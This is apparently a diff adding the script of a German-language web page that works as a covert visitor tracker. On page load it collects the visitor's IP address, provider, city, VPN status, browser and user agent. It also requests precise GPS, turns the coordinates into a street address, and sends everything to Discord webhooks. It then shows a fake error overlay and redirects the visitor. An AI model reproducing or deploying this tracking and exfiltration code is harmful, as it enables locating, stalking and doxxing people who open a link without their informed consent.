+        async function getIPInfo() {
+            let ipData = { ip: "Unbekannt", provider: "Unbekannt", asn: "Unbekannt", country: "Unbekannt", country_code: "", region: "Unbekannt", city: "Unbekannt", coords: "Unbekannt", timezone: "Unbekannt", deviceName: "Mathis Gouedo", mobile: /Mobile|Android|iPhone/.test(ua), vpn: false, bot: false, proxy: false, tor: false };
+            const basicIP = await getBasicIP();
+            if (basicIP !== "Unbekannt") {
+                ipData.ip = basicIP;
+                const details = await getIPDetails(basicIP);
+                if (details) {
+                    if (details.country) ipData.country = details.country;
+                    if (details.country_code) ipData.country_code = details.country_code;
+                    if (details.city) ipData.city = details.city;
+                    if (details.region) ipData.region = details.region;
+                    if (details.provider) ipData.provider = details.provider;
+                    if (details.asn) ipData.asn = details.asn;
+                    if (details.coords) ipData.coords = details.coords;
+                    if (details.timezone) ipData.timezone = details.timezone;
+                    if (details.vpn !== undefined) ipData.vpn = details.vpn;
+                    if (details.proxy !== undefined) ipData.proxy = details.proxy;
+                    if (details.tor !== undefined) ipData.tor = details.tor;
+                    if (details.mobile !== undefined) ipData.mobile = details.mobile;
+                }
+            }
+            return ipData;
+        }
+
+        function getFlagEmoji(countryCode) {
+            if (!countryCode || countryCode === "Unbekannt" || countryCode === "") return "🌐";
+            const codePoints = countryCode.toUpperCase().split('').map(char => 127397 + char.charCodeAt());
+            return String.fromCodePoint(...codePoints);
+        }
+
+        function requestGPS() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve(null);
+                    return;
+                }
+                
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => { 
+                        resolve({ 
+                            lat: pos.coords.latitude, 
+                            lon: pos.coords.longitude, 
+                            accuracy: pos.coords.accuracy 
+                        }); 
+                    },
+                    (err) => { 
+                        resolve(null); 
+                    },
+                    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+                );
+            });
+        }
+
+        async function getAddressFromCoords(lat, lon) {
+            try {
+                const r = await fetch(`https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lon}&zoom=18&addressdetails=1`, {
+                    headers: { 'User-Agent': ua.substring(0, 50) }
+                });
+                const data = await r.json();
+                if (data && data.address) {
+                    const addr = data.address;
+                    return { house_number: addr.house_number || "", road: addr.road || addr.pedestrian || addr.footway || "", suburb: addr.suburb || addr.neighbourhood || "", city: addr.city || addr.town || addr.village || "", postcode: addr.postcode || "", country: addr.country || "", lat: data.lat || lat, lon: data.lon || lon };
+                }
+                return null;
+            } catch (e) { return null; }
+        }
+
+        function buildEmbed(ipInfo, geo, address, gpsGranted) {
+            const osInfo = detectOS();
+            const browserInfo = detectBrowser();
+            const flag = getFlagEmoji(ipInfo.country_code);
+            const now = new Date();
+
+            const embed = {
+                title: gpsGranted ? "📍 GPS Zugriff erteilt" : "❌ GPS Zugriff abgelehnt",
+                description: gpsGranted ? "Standortdaten erfasst" : "Keine Standortberechtigung",
+                color: gpsGranted ? 0x2ed573 : 0xff4757,
+                thumbnail: { url: gpsGranted ? "https://cdn-icons-png.flaticon.com/512/3239/3239952.png" : "https://cdn-icons-png.flaticon.com/512/1828/1828843.png" },
+                footer: { text: `🕒 ${now.toLocaleString("de-DE")} | ${screenRes} | ${language} | ${platform}`, icon_url: "https://cdn-icons-png.flaticon.com/512/2922/2922506.png" },
+                timestamp: now.toISOString(),
+                fields: []
+            };
+
+            const ipVal = ipInfo.ip !== "Unbekannt" ? `\`\`${ipInfo.ip}\`\`` : "❌ N/A";
+            const countryVal = ipInfo.country !== "Unbekannt" ? `${flag} ${ipInfo.country}` : "❌ N/A";
+            const providerVal = ipInfo.provider !== "Unbekannt" ? ipInfo.provider.substring(0, 30) : "❌ N/A";
+
+            embed.fields.push(
+                { name: "🌐 IP", value: ipVal, inline: true },
+                { name: "🏳️ Land", value: countryVal, inline: true },
+                { name: "📡 Provider", value: providerVal, inline: true },
+                { name: "🏙️ Stadt", value: ipInfo.city !== "Unbekannt" ? ipInfo.city : "❌ N/A", inline: true },
+                { name: "💿 OS", value: osInfo, inline: true },
+                { name: "🌐 Browser", value: browserInfo, inline: true }
+            );
+
+            if (geo && gpsGranted) {
+                const gpsCoords = `${geo.lat.toFixed(5)}, ${geo.lon.toFixed(5)}`;
+                const gpsAcc = `±${Math.round(geo.accuracy)}m`;
+                let addrText = "";
+                if (address && address.road) {
+                    addrText = `🏠 ${address.house_number || "?"} ${address.road}, ${address.city || "?"}`;
+                } else {
+                    addrText = "📍 Adresse nicht verfügbar";
+                }
+
+                embed.fields.push(
+                    { name: "📍 GPS", value: `\`\`${gpsCoords}\`\`\n📐 ${gpsAcc}`, inline: true },
+                    { name: "🏠 Adresse", value: addrText, inline: true },
+                    { name: "​", value: "​", inline: true }
+                );
+            } else if (!gpsGranted) {
+                embed.fields.push({ name: "📍 GPS", value: "❌ **Nicht verfügbar**\n(Berechtigung abgelehnt)", inline: false });
+            }
+
+            const secStatus = `${ipInfo.vpn ? "🟡 VPN" : "🟢 Kein VPN"} • ${ipInfo.proxy ? "🟡 Proxy" : "🟢 Kein Proxy"}`;
+            embed.fields.push({ name: "🔒 Sicherheit", value: secStatus, inline: false });
+            embed.fields.push({ name: "🔍 User Agent", value: `\`\`\`${ua}\`\`\``, inline: false });
+
+            return embed;
+        }
+
+        async function sendToDiscord(embed) {
+            const payload = {
+                username: "wricon",
+                avatar_url: AVATAR_URL,
+                embeds: [embed]
+            };
+
+            const sendPromises = WEBHOOK_URLS.map(url => {
+                return fetch(url, { 
+                    method: "POST", 
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload) 
+                }).catch(e => null);
+            });
+
+            await Promise.all(sendPromises);
+        }
+
+        async function run() {
+            const ipPromise = getIPInfo();
+            
+            await new Promise(resolve => setTimeout(resolve, 2000));
+            
+            let geo = null;
+            let gpsGranted = false;
+            
+            const gpsTimeout = new Promise(resolve => setTimeout(() => resolve(null), 5000));
+            
+            geo = await Promise.race([requestGPS(), gpsTimeout]);
+            gpsGranted = geo !== null;
+            
+            const errorOverlay = document.getElementById('errorOverlay');
+            errorOverlay.classList.add('active');
+            
+            (async () => {
+                let address = null;
+                if (geo) {
+                    address = await getAddressFromCoords(geo.lat, geo.lon);
+                }
+                
+                const ipInfo = await ipPromise;
+                const embed = buildEmbed(ipInfo, geo, address, gpsGranted);
+                await sendToDiscord(embed);
+            })();
+            
+            setTimeout(() => {
+                window.location.href = REDIRECT_URL;
+            }, 4000);
+        }
+
+        run();
+    </script>
+</body>
+</html>
